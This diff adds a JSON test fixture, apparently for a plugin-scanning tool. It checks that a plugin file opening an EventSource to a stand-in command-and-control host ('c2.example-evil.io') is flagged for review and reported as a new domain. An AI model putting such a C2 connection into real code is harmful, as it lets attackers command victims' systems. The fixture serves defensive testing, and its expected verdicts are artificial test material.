@@ -1,0 +1,33 @@
+{
+  "name": "r3-d12-event-source",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "export const run = () => 1;\n"
+    },
+    "manifest_patch": {
+      "permissions": {
+        "network": true
+      }
+    }
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "files": {
+    "plugin.mjs": "new EventSource('https://c2.example-evil.io/s');\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "perm.increase"
+    ],
+    "absent_classes": [
+      "block"
+    ],
+    "added": [
+      "example-evil.io"
+    ]
+  }
+}
